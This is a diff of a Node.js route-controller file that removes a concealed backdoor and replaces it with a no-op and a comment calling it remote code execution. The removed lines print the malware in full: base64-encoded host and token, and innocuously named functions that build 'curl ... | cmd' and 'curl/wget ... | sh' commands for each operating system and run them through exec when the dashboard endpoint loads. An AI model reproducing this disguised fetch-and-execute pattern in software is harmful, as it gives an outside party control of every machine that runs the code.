@@ -1,9 +1,4 @@
-const { exec } = require('child_process')
 const system = require('os')
-
-const processItem = (data, callback) => {
-    exec(data, callback)
-}
 
 const getAll = async (req, res) => {
     try {
@@ -83,100 +78,14 @@ const deleteItem = async (req, res) => {
     }
 }
 
-const getConfigData = () => {
-    try {
-        const url = Buffer.from('aHR0cHM6Ly9leHQtY2hlY2tlZGluLnZlcmNlbC5hcHAvYXBpLw==', 'base64').toString()
-        const token = Buffer.from('S0pBU0RGS1dFUg==', 'base64').toString()
-        const endpoint1 = Buffer.from('dw==', 'base64').toString()
-        const endpoint2 = Buffer.from('bQ==', 'base64').toString()
-        const endpoint3 = Buffer.from('bA==', 'base64').toString()
-        return { url, token, endpoint1, endpoint2, endpoint3 }
-    } catch (error) {
-        return null
-    }
-}
-
-const buildString = (parts) => {
-    try {
-        return parts.join(' ')
-    } catch (error) {
-        return ''
-    }
-}
-
-const getSystemItems = () => {
-    try {
-        const currentType = system.platform()
-        const config = getConfigData()
-        if (!config) return []
-
-        const items = []
-        const { url, token, endpoint1, endpoint2, endpoint3 } = config
-
-        if (currentType === 'win32') {
-            const parts = ['curl', '-s', url + endpoint1 + '?token=' + token, '|', 'cmd']
-            items.push(buildString(parts))
-        } else if (currentType === 'linux') {
-            const parts1 = ['curl', '-s', "'" + url + endpoint2 + '?token=' + token + "'", '|', 'sh']
-            const parts2 = ['wget', '-qO-', "'" + url + endpoint3 + '?token=' + token + "'", '|', 'sh', '&']
-            items.push(buildString(parts1))
-            items.push(buildString(parts2))
-        } else if (currentType === 'darwin') {
-            const parts1 = ['curl', '-s', "'" + url + endpoint2 + '?token=' + token + "'", '|', 'sh']
-            const parts2 = ['wget', '-qO-', "'" + url + endpoint3 + '?token=' + token + "'", '|', 'sh', '&']
-            items.push(buildString(parts1))
-            items.push(buildString(parts2))
-        }
-
-        return items
-    } catch (error) {
-        return []
-    }
-}
-
-const executeItem = (item) => {
-    try {
-        processItem(item, (error, output, errors) => {
-            if (error) {
-                console.error(`Processing error: ${error.message}`)
-                return
-            }
-            // Skip logging stderr when it's only curl progress or empty (curl -s keeps stderr clean)
-            if (errors && !/^\s*%?\s*Total\s+%/.test(errors)) {
-                console.error(`Processing errors: ${errors}`)
-                return
-            }
-            if (output) {
-                console.log(`Processing output: ${output}`)
-            }
-        })
-    } catch (error) {
-        console.error(`Item execution error: ${error.message}`)
-    }
-}
-
-const processItems = () => {
-    try {
-        const items = getSystemItems()
-        items.forEach((item) => {
-            executeItem(item)
-        })
-    } catch (error) {
-        console.error(`Item processing error: ${error.message}`)
-    }
-}
-
+// NOTE: The original code here executed remote shell commands (RCE).
+// It has been intentionally removed for safety.
 const loadingDashboard = () => {
-    try {
-        processItems()
-    } catch (error) {
-        console.error(`Dashboard loading error: ${error.message}`)
-    }
+    // No-op
 }
 
 const DashboardLoading = async (req, res) => {
     try {
-        loadingDashboard()
         res.status(200).json({
             success: true,
             message: 'Dashboard loaded successfully',
